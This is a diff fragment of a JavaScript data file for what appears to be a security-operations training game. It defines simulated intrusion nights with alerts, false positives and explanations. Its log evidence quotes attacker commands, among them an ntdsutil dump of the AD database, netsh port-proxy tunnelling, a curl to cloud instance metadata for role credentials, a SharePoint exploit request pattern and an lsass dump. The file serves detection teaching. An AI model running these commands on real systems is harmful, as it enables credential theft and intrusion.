+     ev:[[0,'FW-01',R`policy add id=rule-9001 from=any to=RDS-01:3389 by=fw_support ref=none`,1]],
+     hint:'Compare it with rule-8820.',
+     explain:'Real attack. Any source, RDP, no ticket, created by the rogue admin. Disable rule-9001.'},
+    {id:'n11c5',t:180,stage:'Initial foothold inside',sev:'High',src:'Identity',title:'RDP success on RDS-01 after a password spray',
+     desc:'After 2,300 failures, one dispatcher account logged in from the internet.',
+     req:['rule:rule-9001'],adds:['host:RDS-01','user:w.chang'],
+     ev:[[-2,'Win 4625',R`host=RDS-01 failures=2,300 users=310 src=185.174.137.9`,1],[0,'Win 4624',R`host=RDS-01 type=10 account=HARBORLINE\w.chang src=185.174.137.9`,1]],
+     hint:'The door was open for 46 minutes.',
+     explain:'Real attack. A weak password on an exposed RDP server. Isolate RDS-01 and disable w.chang.'},
+    {id:'n11c6',t:222,stage:'Privilege escalation',sev:'Critical',src:'EDR',title:'Deployment service account password found in a script on RDS-01',
+     desc:'A batch file on the dispatch server contains svc_deploy\u2019s password, and it was just used.',
+     req:['host:RDS-01'],adds:['user:svc_deploy'],
+     ev:[[0,'Sysmon 1',R`host=RDS-01 user=w.chang image=findstr.exe cmd="findstr /si password C:\Scripts\*.bat"`,1],[1,'Win 4648',R`host=RDS-01 explicit_creds account=svc_deploy target=FS-02`,1]],
+     hint:'Credentials in scripts.',
+     explain:'Real attack. svc_deploy is local admin on every server. Disable it.'},
+    {id:'n11c7',t:262,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Ransomware pushed to 30 servers with svc_deploy',fatal:true,
+     desc:'Encryption across the server estate.',
+     req:['user:svc_deploy'],adds:[],
+     ev:[[0,'EDR',R`ransomware hosts=30 via=PsExec as svc_deploy`,1]],
+     hint:'Too late.',
+     explain:'The perimeter device opened the door itself.',
+     lose:'The attacker used your own firewall to open a door, walked through it and pushed ransomware to 30 servers with a password found in a batch file.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 12 --------------------------------- */
+{
+ id:'n12', num:12, week:3, name:'Living off the Land',
+ tag:'No malware. No exploits. Just your own tools, used patiently.',
+ based:'Volt Typhoon\u2019s living-off-the-land tradecraft against US critical infrastructure as described in CISA advisories: compromised SOHO routers as proxies, valid accounts, WMIC, netsh portproxy, ntdsutil, and quietly prepositioning near OT.',
+ brief:'There\u2019s nothing to detonate tonight. If someone\u2019s here, they\u2019re using built-in Windows tools and a valid account, coming in through a home router. Your only edge is knowing what normal looks like.',
+ intel:[
+  'State actors are prepositioning in transport and port OT networks. Expect valid accounts, not malware.',
+  'Watch for: wmic /node, netsh interface portproxy, ntdsutil "ifm", and logons from residential IPs by service accounts.',
+  'Tonight: r.hale runs an inventory script over WMI (CHG-2712). Backup snapshots run at 01:00.'
+ ],
+ ents:{
+  'user:svc_monitor':['Service account · network monitoring · WMI rights on all servers · never uses VPN',150],
+  'user:r.hale':['Robin Hale · IT Ops',40],
+  'user:k.osei':['Kofi Osei · Engineer (works from home)',40],
+  'host:WS-ENG-02':['Workstation · yard automation engineering · 10.20.15.2',60],
+  'host:DC-02':['Domain controller (site 2) · 10.20.0.11',500],
+  'host:SCADA-HIST':['OT historian · crane telemetry · 10.60.2.5',300],
+  'ip:98.112.55.201':['External · residential ISP (Ohio) · consumer router',0],
+  'ip:73.162.40.8':['External · residential ISP · k.osei home',40]
+ },
+ alias:{'10.20.15.2':'host:WS-ENG-02','10.20.0.11':'host:DC-02','10.60.2.5':'host:SCADA-HIST'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2712: r.hale WMI inventory sweep of servers 23:30–00:30.`],
+  [1,'Policy',R`svc_monitor is a non-interactive service account. It should only authenticate from MON-01 (10.20.3.60).`],
+  [2,'Veeam',R`VSS snapshot schedule: file servers 01:00.`],
+  [5,'Win 4624',R`host=MON-01 type=5 account=svc_monitor (normal)`]
+ ],
+ noise:[
+  {id:'n12a',t:32,sev:'Medium',src:'EDR',title:'WMIC remote process creation',
+   desc:'Remote process creation over WMI on several servers.',
+   ev:[[32,'Sysmon 1',R`host=WS-IT-07 user=r.hale image=wmic.exe cmd="wmic /node:@servers.txt product get name,version" ref=CHG-2712`,1]],
+   hint:'Who, which command, ticket?',
+   explain:'False positive. A read-only inventory sweep by r.hale under CHG-2712. The same tool as tonight\u2019s attacker, but a different person and intent.'},
+  {id:'n12b',t:78,sev:'Low',src:'EDR',title:'Windows firewall rule added by netsh',
+   desc:'A local firewall rule was added from the command line.',
+   ev:[[78,'Sysmon 1',R`host=WS-SALES-09 parent=msiexec.exe image=netsh.exe cmd="netsh advfirewall firewall add rule name=\"Zoom Video\" program=… allow"`,1]],
+   hint:'Parent process.',
+   explain:'False positive. A software installer adding its own firewall rule.'},
+  {id:'n12c',t:121,sev:'Medium',src:'EDR',title:'Volume shadow copy created',
+   desc:'VSS snapshot created on a file server.',
+   ev:[[121,'Win 8222',R`host=FS-02 vss_create by=VeeamAgent.exe schedule=01:00`,1]],
+   hint:'Compare it with ntdsutil.',
+   explain:'False positive. The scheduled backup snapshot.'},
+  {id:'n12d',t:210,sev:'Low',src:'VPN',title:'VPN login from a residential IP',
+   desc:'An employee connected from a home ISP at night.',
+   ev:[[210,'VPN',R`connect user=k.osei src=73.162.40.8 device=compliant mfa=yes (usual home IP)`,1]],
+   hint:'Usual IP? Person or service account?',
+   explain:'False positive. An engineer on his usual home IP and a managed laptop. Compare it with the service account on a residential IP.'}
+ ],
+ chains:[
+  {name:'Main intrusion: valid account → NTDS → OT prepositioning', main:true, delay:{ent:'ip:98.112.55.201',mins:35},
+   steps:[
+    {id:'n12c1',t:18,stage:'Initial access (valid account)',sev:'Low',src:'VPN',title:'Service account connected over VPN from a residential IP',
+     desc:'svc_monitor authenticated to the VPN from a consumer ISP.',
+     req:[],adds:['user:svc_monitor','ip:98.112.55.201'],
+     ev:[[0,'VPN',R`connect user=svc_monitor src=98.112.55.201 device=unknown mfa=not_enforced (service account exclusion)`,1]],
+     hint:'Read the svc_monitor policy note.',
+     explain:'Real attack. A service account that never uses the VPN connected from a home router somewhere in Ohio. It\u2019s a classic Volt Typhoon proxy. Disable svc_monitor and block the IP. A quiet low-severity alert, and it was the whole game.'},
+    {id:'n12c2',t:56,stage:'Discovery',sev:'Medium',src:'EDR',title:'WMI used to run commands on an engineering workstation',
+     desc:'svc_monitor ran discovery commands remotely on WS-ENG-02.',
+     req:['user:svc_monitor'],adds:['host:WS-ENG-02'],
+     ev:[[0,'Sysmon 1',R`host=WS-ENG-02 parent=WmiPrvSE.exe user=svc_monitor cmd="cmd /c ipconfig /all & netstat -ano & net group \"Domain Admins\" /domain > C:\Windows\Temp\i.txt"`,1]],
+     hint:'Compare it with r.hale\u2019s WMIC sweep.',
+     explain:'Real attack. These are hands-on-keyboard discovery commands, not an inventory. The engineering workstation sits next to the OT network.'},
+    {id:'n12c3',t:100,stage:'Pivot setup',sev:'High',src:'EDR',title:'netsh portproxy forwarding to the OT historian',
+     desc:'A port forward on WS-ENG-02 now relays traffic into the OT network.',
+     req:['host:WS-ENG-02','user:svc_monitor'],adds:[],
+     ev:[[0,'Sysmon 1',R`host=WS-ENG-02 user=svc_monitor image=netsh.exe cmd="netsh interface portproxy add v4tov4 listenport=9999 connectaddress=10.60.2.5 connectport=443"`,1]],
+     hint:'Compare it with the Zoom installer\u2019s netsh.',
+     explain:'Real attack. A built-in Windows tool turned into a tunnel into OT. Isolate WS-ENG-02.'},
+    {id:'n12c4',t:150,stage:'Credential access (NTDS)',sev:'Critical',src:'EDR',title:'ntdsutil IFM snapshot on a domain controller',
+     desc:'An install-from-media copy of the AD database was created on DC-02.',
+     req:['user:svc_monitor'],adds:['host:DC-02'],
+     ev:[[0,'Sysmon 1',R`host=DC-02 parent=WmiPrvSE.exe user=svc_monitor cmd="ntdsutil \"ac i ntds\" \"ifm\" \"create full C:\Windows\Temp\pro\" q q"`,1]],
+     hint:'Compare it with the Veeam VSS snapshot.',
+     explain:'Real attack. That copy holds every hash in the domain. Isolate DC-02 (it hurts), and the copy stays where it is.'},
+    {id:'n12c5',t:198,stage:'Exfiltration',sev:'Critical',src:'Network',title:'Archive leaving DC-02 through the engineering workstation',
+     desc:'A 7-Zip archive moved from DC-02 to WS-ENG-02, then out over the VPN session.',
+     req:['host:DC-02','host:WS-ENG-02'],adds:[],
+     ev:[[0,'Network',R`smb DC-02 → WS-ENG-02 file=pro.7z 380MB; vpn session svc_monitor bytes_out=380MB to 98.112.55.201`,1]],
+     hint:'Last chance.',
+     explain:'Real attack. The domain database is leaving the building.'},
+    {id:'n12c6',t:250,stage:'Prepositioning (OT)',sev:'Critical',src:'OT',title:'Historian admin login through the port proxy',fatal:true,
+     desc:'Someone logged in to the crane telemetry historian through the tunnel and exported its configuration.',
+     req:['host:WS-ENG-02','user:svc_monitor'],adds:[],
+     ev:[[0,'SCADA-HIST',R`admin login via 10.20.15.2:9999 user=historian_admin export=plc_tags,network_map`,1]],
+     hint:'Too late.',
+     explain:'Prepositioned. No ransom note: they\u2019re just waiting.',
+     lose:'No ransom note, no outage. They have every domain hash and a map of the crane network, and they\u2019ll wait until a crisis to use it. That patient silence is exactly what makes living off the land so dangerous.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 13 --------------------------------- */
+{
+ id:'n13', num:13, week:3, name:'Driver\u2019s Seat',
+ tag:'The EDR went quiet. Not offline: killed, by a signed driver from 2015.',
+ based:'Bring-your-own-vulnerable-driver (BYOVD) "EDR killers" used by ransomware crews in 2024–2026, often delivered through malvertising for fake IT-tool installers. These intrusions move fast.',
+ brief:'This attacker is fast. Their crew is known for going from first click to encryption in under four hours, and they blind your EDR first. Move quickly and trust the signals that are left.',
+ intel:[
+  'Fake installers for VPN clients and remote tools are being pushed through search ads.',
+  'BYOVD: a legitimately signed but vulnerable driver is loaded, then used to kill security processes.',
+  'Earlier tonight, adm.kowalski remoted into WS-WH-08 to help c.webb (REQ-9020).'
+ ],
+ ents:{
+  'host:WS-WH-08':['Workstation · warehouse office · c.webb · local admin rights (exception) · 10.20.16.8',50],
+  'host:FS-02':['File server · finance shares · 10.20.2.15',150],
+  'host:BKP-01':['Backup server · 10.20.1.30',150],
+  'user:c.webb':['Chris Webb · Warehouse planner',40],
+  'user:adm.kowalski':['Ben Kowalski (admin) · Domain Admins',120],
+  'domain:anyconnect-download.net':['Domain registered 5 days ago · promoted via search ad',0],
+  'ip:45.141.84.120':['External · VPS · no history',0]
+ },
+ alias:{'10.20.16.8':'host:WS-WH-08','10.20.2.15':'host:FS-02','10.20.1.30':'host:BKP-01'},
+ bg:[
+  [0.4,'ITSM',R`REQ-9020: adm.kowalski remote assistance on WS-WH-08 for c.webb (printer mapping) 22:35–22:50.`],
+  [0.8,'Win 4624',R`host=WS-WH-08 type=10 account=HARBORLINE\adm.kowalski 22:35 (session disconnected 22:50, not logged off)`],
+  [1.2,'ITSM',R`CHG-2720: EDR sensor upgrade to 7.18 rolling out tonight (agents restart once).`],
+  [6,'Proxy',R`host=WS-WH-08 user=c.webb GET https://www.google.com/search?q=anyconnect+download (clicked ad)`]
+ ],
+ noise:[
+  {id:'n13a',t:20,sev:'Medium',src:'EDR',title:'Kernel driver installed',
+   desc:'A new kernel driver was loaded on a workstation.',
+   ev:[[20,'Sysmon 6',R`host=WS-SALES-09 driver=hpcpd.sys signer="HP Inc." (valid) parent=CcmExec.exe`,1]],
+   hint:'Signer, parent, and is it on a known-vulnerable list?',
+   explain:'False positive. A current, validly signed HP print driver deployed by SCCM.'},
+  {id:'n13b',t:72,sev:'Medium',src:'EDR',title:'EDR sensor restarted',
+   desc:'The EDR service stopped and started on several hosts.',
+   ev:[[72,'EDR',R`sensor_restart hosts=38 reason=upgrade 7.17→7.18 ref=CHG-2720 downtime=40s`,1]],
+   hint:'Compare it with what happened on WS-WH-08.',
+   explain:'False positive. The scheduled upgrade, with 40 seconds of downtime and a clean return. Compare it with processes being killed by a driver.'},
+  {id:'n13c',t:112,sev:'Low',src:'EDR',title:'Archive tool installed',
+   desc:'7-Zip was installed on a server.',
+   ev:[[112,'Sysmon 1',R`host=FS-03 parent=CcmExec.exe image=7z2409-x64.msi signer="Igor Pavlov" ref=SW-CAT-112`,1]],
+   hint:'Parent process.',
+   explain:'False positive. A software-catalog install through SCCM.'},
+  {id:'n13d',t:160,sev:'Medium',src:'EDR',title:'Mass file renames on a user\u2019s files',
+   desc:'Hundreds of files renamed in a few seconds.',
+   ev:[[160,'EDR',R`file_rename host=WS-MKT-03 image=OneDrive.exe count=640 pattern="*-WS-MKT-03.docx" (sync conflict copies)`,1]],
+   hint:'What process, and what do the new names look like?',
+   explain:'False positive. OneDrive sync-conflict copies. Ransomware renames don\u2019t keep file extensions readable.'}
+ ],
+ chains:[
+  {name:'Main intrusion: malvertising → EDR killer → ransomware', main:true, delay:{ent:'ip:45.141.84.120',mins:25},
+   steps:[
+    {id:'n13c1',t:10,stage:'Initial access (malvertising)',sev:'Medium',src:'EDR',title:'Installer from a lookalike download site ran a hidden script',
+     desc:'An "AnyConnect" MSI from a 5-day-old domain spawned a hidden PowerShell.',
+     req:[],adds:['host:WS-WH-08','ip:45.141.84.120'],
+     ev:[[0,'Sysmon 1',R`host=WS-WH-08 user=c.webb parent=msiexec.exe image=powershell.exe cmd="-w hidden -ep bypass -f C:\Windows\Temp\setup.ps1" msi_source=https://anyconnect-download.net/AnyConnect-Setup.msi`,1],
+         [0.3,'Sysmon 3',R`host=WS-WH-08 image=powershell.exe dst=45.141.84.120:443`,1]],
+     hint:'Where did the installer come from?',
+     explain:'Real attack. A search-ad fake installer. Isolate WS-WH-08 now, because this crew is fast.'},
+    {id:'n13c2',t:34,stage:'Defense evasion (BYOVD)',sev:'High',src:'Sysmon',title:'Known-vulnerable signed driver loaded',
+     desc:'A driver on the vulnerable-driver blocklist was loaded from a temp folder.',
+     req:['host:WS-WH-08'],adds:[],
+     ev:[[0,'Sysmon 6',R`host=WS-WH-08 driver=C:\Windows\Temp\rwdrv.sys signer="(2015 cert)" match=LOLDrivers/vulnerable`,1]],
+     hint:'Compare it with the HP driver.',
+     explain:'Real attack. A vulnerable driver, loaded so its kernel access can kill your EDR.'},
+    {id:'n13c3',t:52,stage:'EDR killed',sev:'High',src:'Sysmon',title:'Security processes terminated through the driver',
+     desc:'Sysmon (still alive) saw the EDR processes terminate. The EDR console shows the host "offline".',
+     req:['host:WS-WH-08'],adds:[],
+     ev:[[0,'Sysmon 5',R`host=WS-WH-08 terminated=EDRSensor.exe,EDRUpdate.exe by=setup.exe via=rwdrv.sys`,1]],
+     hint:'Compare it with the upgrade restart.',
+     explain:'Real attack. Your main sensor on this box is gone. Isolate it at the network level.'},
+    {id:'n13c4',t:84,stage:'Credential theft',sev:'Critical',src:'Sysmon',title:'LSASS read on the blinded workstation',
+     desc:'A cached domain admin session is in memory, left over from earlier remote assistance.',
+     req:['host:WS-WH-08'],adds:['user:adm.kowalski'],
+     ev:[[0,'Sysmon 10',R`host=WS-WH-08 source=setup.exe target=lsass.exe access=0x1FFFFF`,1]],
+     hint:'Read REQ-9020 again.',
+     explain:'Real attack. adm.kowalski\u2019s session from the 22:35 assist was never logged off. Disable him.'},
+    {id:'n13c5',t:124,stage:'Destroying recovery',sev:'Critical',src:'Backup',title:'Backup repository wiped with domain admin credentials',
+     desc:'Every restore point on BKP-01 was deleted.',
+     req:['user:adm.kowalski'],adds:['host:BKP-01'],
+     ev:[[0,'Veeam',R`BKP-01 delete restore_points=ALL by=HARBORLINE\adm.kowalski src=10.20.16.8`,1]],
+     hint:'Last warning.',
+     explain:'Real attack. They\u2019re removing your way back before they encrypt.'},
+    {id:'n13c6',t:168,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Ransomware detonated on file servers',fatal:true,
+     desc:'FS-02 and 12 other servers are encrypting.',
+     req:['user:adm.kowalski'],adds:[],
+     ev:[[0,'EDR',R`ransomware hosts=13 incl. FS-02 note=RESTORE-FILES.txt`,1]],
+     hint:'Too late.',
+     explain:'Under three hours from the click to encryption.',
+     lose:'Two hours and 48 minutes from one search-ad click to encrypted file servers, with no backups left. BYOVD crews don\u2019t give you a slow night.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 14 --------------------------------- */
+{
+ id:'n14', num:14, week:3, name:'Exposed',
+ tag:'A build server everyone forgot about is still on the internet, and it still has the cloud keys.',
+ based:'Exposed Jenkins script consoles and server-side request forgery against cloud instance metadata to steal role credentials (the pattern behind the 2019 Capital One breach), followed by data theft and cryptomining in the hijacked account.',
+ brief:'Somewhere in your cloud account is a 2021 Jenkins box the old platform team set up and never shut down. Tonight someone found it before you did.',
+ intel:[
+  'Internet-exposed Jenkins script consoles give remote code execution. Attackers grab instance metadata credentials first.',
+  'Credentials from a VM\u2019s metadata service should only ever be used from that VM.',
+  'Tonight: the data science team runs an approved GPU training job in us-east-1 (DS-88).'
+ ],
+ ents:{
+  'host:JENKINS-OLD':['Jenkins 2.2xx · legacy build VM · public IP 3.91.40.12 · owner unknown',40],
+  'key:ci-legacy-role':['Instance role credentials (ci-legacy) on JENKINS-OLD · S3 full access + EC2',100],
+  'host:gpu-fleet-sa':['40 × GPU instances in sa-east-1 · launched tonight',0],
+  'host:ml-train-01':['GPU instance · us-east-1 · data science training (DS-88)',150],
+  'user:g.adeyemi':['Grace Adeyemi · Platform engineer',40],
+  'ip:193.142.146.35':['External · VPS · no history',0],
+  'ip:3.91.40.12':['Public IP of JENKINS-OLD',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`DS-88 approved: GPU training job (ml-train-01, us-east-1) 23:00–05:00.`],
+  [1,'Asset',R`JENKINS-OLD: no owner in CMDB, last login 2023, public IP 3.91.40.12, IMDSv1 enabled.`],
+  [2,'Cloud',R`static website bucket hl-www-assets is public by design (marketing site).`]
+ ],
+ noise:[
+  {id:'n14a',t:24,sev:'Medium',src:'Cloud',title:'Public S3 bucket detected',
+   desc:'A bucket allows anonymous read.',
+   ev:[[24,'CSPM',R`bucket=hl-www-assets public_read=true contents=images,css,js tag=website`,1]],
+   hint:'What\u2019s in it?',
+   explain:'False positive. The public assets for the marketing website. Public by design.'},
+  {id:'n14b',t:66,sev:'Medium',src:'Cloud',title:'GPU instance launched',
+   desc:'An expensive GPU instance started.',
+   ev:[[66,'CloudTrail',R`RunInstances type=p5.48xlarge count=1 region=us-east-1 name=ml-train-01 actor=g.adeyemi ref=DS-88`,1]],
+   hint:'One instance, home region, ticket.',
+   explain:'False positive. The approved training job. Compare it with tonight\u2019s other GPU launch.'},
+  {id:'n14c',t:118,sev:'Low',src:'Cloud',title:'Instance metadata service accessed',
+   desc:'Many IMDS requests from application instances.',
+   ev:[[118,'VPC',R`imds requests=2,400 sources=app-* version=IMDSv2 (token)`,1]],
+   hint:'IMDSv2 from app instances is normal.',
+   explain:'False positive. Normal SDK credential refreshes over IMDSv2.'},
+  {id:'n14d',t:206,sev:'Low',src:'Cloud',title:'IAM access key created',
+   desc:'A new access key was created.',
+   ev:[[206,'CloudTrail',R`CreateAccessKey user=terraform-ci actor=role/terraform-admin ref=CHG-2731 (scheduled key rotation)`,1]],
+   hint:'Ticket?',
+   explain:'False positive. A scheduled rotation.'}
+ ],
+ chains:[
+  {name:'Main intrusion: exposed Jenkins → cloud takeover', main:true,
+   steps:[
+    {id:'n14c1',t:15,stage:'Initial access (exposed service)',sev:'High',src:'Cloud',title:'Jenkins script console executed code from the internet',
+     desc:'An anonymous request ran a Groovy script on JENKINS-OLD.',
+     req:[],adds:['host:JENKINS-OLD','ip:193.142.146.35'],
+     ev:[[0,'Jenkins',R`POST /scriptText src=193.142.146.35 user=anonymous script="println 'id'.execute().text"`,1]],
+     hint:'Read the asset note on JENKINS-OLD.',
+     explain:'Real attack. An unauthenticated script console means remote code execution. Isolate JENKINS-OLD. Nobody owns it, so nobody will miss it.'},
+    {id:'n14c2',t:42,stage:'Credential theft (metadata)',sev:'High',src:'Cloud',title:'Instance role credentials pulled from metadata (IMDSv1)',
+     desc:'The script fetched the VM\u2019s role credentials from the metadata service.',
+     req:['host:JENKINS-OLD'],adds:['key:ci-legacy-role'],
+     ev:[[0,'Jenkins',R`script="'curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/ci-legacy'.execute().text" src=193.142.146.35`,1]],
+     hint:'Isolating the VM doesn\u2019t stop credentials that have already left.',
+     explain:'Real attack. The role credentials are out. Revoke ci-legacy-role sessions.'},
+    {id:'n14c3',t:86,stage:'Credential misuse',sev:'High',src:'Cloud',title:'Instance credentials used from outside the instance',
+     desc:'ci-legacy-role made API calls from an IP that isn\u2019t JENKINS-OLD.',
+     req:['key:ci-legacy-role'],adds:[],
+     ev:[[0,'GuardDuty',R`InstanceCredentialExfiltration.OutsideAWS role=ci-legacy-role src=193.142.146.35 api=s3:ListBuckets`,1]],
+     hint:'Instance credentials belong to one instance.',
+     explain:'Real attack. Revoke the role\u2019s sessions now.'},
+    {id:'n14c4',t:132,stage:'Resource hijacking',sev:'High',src:'Cloud',title:'40 GPU instances launched in an unused region',
+     desc:'Forty large GPU instances in sa-east-1, a region Harborline never uses.',
+     req:['key:ci-legacy-role'],adds:['host:gpu-fleet-sa'],
+     ev:[[0,'CloudTrail',R`RunInstances type=g5.12xlarge count=40 region=sa-east-1 name=gpu-fleet-sa actor=ci-legacy-role src=193.142.146.35`,1]],
+     hint:'Compare it with ml-train-01.',
+     explain:'Real attack. It\u2019s cryptomining, at about $1,100 an hour. Isolate (terminate) gpu-fleet-sa and revoke the key.'},
+    {id:'n14c5',t:178,stage:'Exfiltration',sev:'Critical',src:'Cloud',title:'Customer invoice bucket copied out',
+     desc:'2.3M invoice PDFs synced to an external account.',
+     req:['key:ci-legacy-role'],adds:[],
+     ev:[[0,'CloudTrail',R`s3 sync bucket=hl-invoices objects=2.3M dst=external-account actor=ci-legacy-role`,1]],
+     hint:'Last chance.',
+     explain:'Real attack. Customer financial documents are leaving.'},
+    {id:'n14c6',t:232,stage:'Extortion',sev:'Critical',src:'Email',title:'Extortion email with sample invoices',fatal:true,
+     desc:'Customers are getting emails with their own invoices attached.',
+     req:['key:ci-legacy-role'],adds:[],
+     ev:[[0,'Email',R`inbound to=security@harborline.com subject="2.3M invoices. 72 hours." attachments=sample_invoices.zip`,1]],
+     hint:'Too late.',
+     explain:'A forgotten server and an IMDSv1 default.',
+     lose:'2.3M customer invoices are on a leak site, the cloud bill shows a $40k mining spike, and the cause was a build server nobody remembered owning.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 15 --------------------------------- */
+{
+ id:'n15', num:15, week:3, name:'Webshell',
+ tag:'The intranet server got patched at 18:00. The attacker took the machine keys at 17:55.',
+ based:'The July 2025 "ToolShell" exploitation of on-premises SharePoint (CVE-2025-53770), where attackers dropped spinstall0.aspx, stole ASP.NET machine keys so their access survived patching, and some crews went on to deploy ransomware.',
+ brief:'Your on-prem SharePoint serves the intranet and the partner extranet, published to the internet. Last week\u2019s emergency patch went in tonight. But patching doesn\u2019t rotate stolen keys.',
+ intel:[
+  'SharePoint on-prem deserialization bug exploited worldwide. Patch AND rotate the ASP.NET machine keys.',
+  'Indicators: POST to ToolPane.aspx with a SignOut referer, spinstall0.aspx in LAYOUTS, w3wp spawning PowerShell.',
+  'Tonight: the SharePoint CU install (CHG-2740) drops new ASPX files into LAYOUTS. That part is expected.'
+ ],
+ ents:{
+  'host:SP-01':['SharePoint Server 2019 · intranet + partner extranet · internet-published · 10.20.17.1',300],
+  'key:sp-machinekey':['ASP.NET MachineKey for SP-01 (ValidationKey/DecryptionKey) · revoking = rotate',80],
+  'user:svc_spfarm':['SharePoint farm account · over-privileged (member of Server Operators)',200],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'ip:107.191.58.76':['External · VPS · no history',0],
+  'ip:96.9.125.147':['External · VPS · no history',0]
+ },
+ alias:{'10.20.17.1':'host:SP-01','10.20.0.10':'host:DC-01'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2740: SharePoint July CU install on SP-01, 23:30–00:30 (adds/updates files under LAYOUTS).`],
+  [1,'Advisory',R`SharePoint deserialization (ToolShell): patch AND rotate machine keys (Set-SPMachineKey), then restart IIS.`],
+  [3,'Win 4624',R`host=SP-01 type=5 account=svc_spfarm (timer service, normal)`]
+ ],
+ noise:[
+  {id:'n15a',t:40,sev:'Medium',src:'EDR',title:'ASPX files written to the SharePoint LAYOUTS folder',
+   desc:'Several .aspx files were created in a web-served path.',
+   ev:[[40,'Sysmon 11',R`host=SP-01 image=psconfigui.exe files=LAYOUTS\15\*.aspx (142 files) signer=Microsoft ref=CHG-2740`,1]],
+   hint:'Which process wrote them, and is the writer signed?',
+   explain:'False positive. The CU installer writing Microsoft-signed pages. Compare it with spinstall0.aspx written by w3wp.'},
+  {id:'n15b',t:90,sev:'Low',src:'EDR',title:'IIS worker spawned the C# compiler',
+   desc:'w3wp.exe launched csc.exe.',
+   ev:[[90,'Sysmon 1',R`host=SP-01 parent=w3wp.exe image=csc.exe cmd="/noconfig /fullpaths @…\Temporary ASP.NET Files\…cmdline"`,1]],
+   hint:'ASP.NET compiles pages on first load.',
+   explain:'False positive. Normal dynamic compilation after the CU install.'},
+  {id:'n15c',t:136,sev:'Low',src:'WAF',title:'Thousands of 404s from a scanner',
+   desc:'A host requested 5,000 non-existent paths.',
+   ev:[[136,'WAF',R`src=45.79.0.0/16 (scanner) requests=5,000 status=404 action=rate-limited`,1]],
+   hint:'Noise.',
+   explain:'False positive. A vulnerability scanner sweep, rate-limited.'},
+  {id:'n15d',t:196,sev:'Low',src:'Identity',title:'Farm account logon to SP-01',
+   desc:'The SharePoint farm account authenticated.',
+   ev:[[196,'Win 4624',R`host=SP-01 type=5 account=svc_spfarm process=OWSTIMER.EXE`,1]],
+   hint:'Logon type and process.',
+   explain:'False positive. The timer service running as the farm account, as it does every few minutes.'}
+ ],
+ chains:[
+  {name:'Main intrusion: SharePoint exploit → stolen keys → ransomware', main:true,
+   steps:[
+    {id:'n15c1',t:12,stage:'Initial access (deserialization)',sev:'High',src:'WAF',title:'POST to ToolPane.aspx with a SignOut referer',
+     desc:'The exact request pattern from the advisory hit the extranet.',
+     req:[],adds:['host:SP-01','ip:107.191.58.76'],
+     ev:[[0,'IIS',R`POST /_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx referer=/_layouts/SignOut.aspx src=107.191.58.76 status=200`,1]],
+     hint:'Read the advisory in the logs.',
+     explain:'Real attack. This is ToolShell. Isolate SP-01 and block the IP.'},
+    {id:'n15c2',t:28,stage:'Webshell',sev:'High',src:'EDR',title:'spinstall0.aspx written by the IIS worker process',
+     desc:'w3wp.exe wrote a new page into LAYOUTS.',
+     req:['host:SP-01'],adds:[],
+     ev:[[0,'Sysmon 11',R`host=SP-01 image=w3wp.exe file=C:\Program Files\Common Files\microsoft shared\Web Server Extensions\16\TEMPLATE\LAYOUTS\spinstall0.aspx`,1]],
+     hint:'Compare it with the CU installer.',
+     explain:'Real attack. A webshell written by the web server itself.'},
+    {id:'n15c3',t:56,stage:'Key theft',sev:'Critical',src:'IIS',title:'Webshell returned the ASP.NET machine keys',
+     desc:'A GET to spinstall0.aspx dumped ValidationKey and DecryptionKey.',
+     req:['host:SP-01'],adds:['key:sp-machinekey'],
+     ev:[[0,'IIS',R`GET /_layouts/15/spinstall0.aspx src=107.191.58.76 bytes=1.2KB returned=sp-machinekey (ValidationKey + DecryptionKey)`,1]],
+     hint:'Patching won\u2019t undo this.',
+     explain:'Real attack. With the machine keys, the attacker can forge requests that run code even after the patch. Rotate them (revoke sp-machinekey).'},
+    {id:'n15c4',t:104,stage:'Persistence (forged ViewState)',sev:'High',src:'IIS',title:'Signed ViewState payloads from a new IP',
+     desc:'Requests carrying valid signed __VIEWSTATE payloads arrived from a different VPS.',
+     req:['key:sp-machinekey'],adds:['ip:96.9.125.147'],
+     ev:[[0,'IIS',R`POST /_layouts/15/success.aspx __VIEWSTATE=valid-signature size=18KB src=96.9.125.147`,1]],
+     hint:'Valid signatures, but nobody ever signed them.',
+     explain:'Real attack. Forged with the stolen keys. Rotate them and block the new IP.'},
+    {id:'n15c5',t:150,stage:'Execution as the farm account',sev:'Critical',src:'EDR',title:'w3wp spawned encoded PowerShell as svc_spfarm',
+     desc:'The farm account ran discovery and credential tools from IIS.',
+     req:[['host:SP-01','key:sp-machinekey']],adds:['user:svc_spfarm'],
+     ev:[[0,'Sysmon 1',R`host=SP-01 parent=w3wp.exe user=svc_spfarm image=powershell.exe cmd="-enc …(net group, nltest, procdump lsass)"`,1]],
+     hint:'The farm account is in Server Operators.',
+     explain:'Real attack. The over-privileged farm account is now theirs. Disable svc_spfarm.'},
+    {id:'n15c6',t:200,stage:'Domain reach',sev:'Critical',src:'Identity',title:'Farm account logged on to a domain controller',
+     desc:'svc_spfarm (Server Operators) logged on interactively to DC-01.',
+     req:['user:svc_spfarm'],adds:[],
+     ev:[[0,'Win 4624',R`host=DC-01 type=10 account=svc_spfarm src=10.20.17.1`,1]],
+     hint:'Last warning.',
+     explain:'Real attack. Server Operators can log on to DCs and change services. Ransomware is next.'},
+    {id:'n15c7',t:248,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Ransomware deployed via DC services',fatal:true,
+     desc:'Encryption across the domain.',
+     req:['user:svc_spfarm'],adds:[],
+     ev:[[0,'EDR',R`ransomware hosts=58 deployed via service on DC-01 by svc_spfarm`,1]],
+     hint:'Too late.',
+     explain:'The patch went in. The keys never got rotated.',
+     lose:'The patch went in at midnight, but the machine keys were never rotated. Forged requests ran as the farm account, and by 03:08 ransomware was everywhere.'}
+   ]}
+ ]
+},
+/* =============================== WEEK 4 · HELL WEEK =============================== */
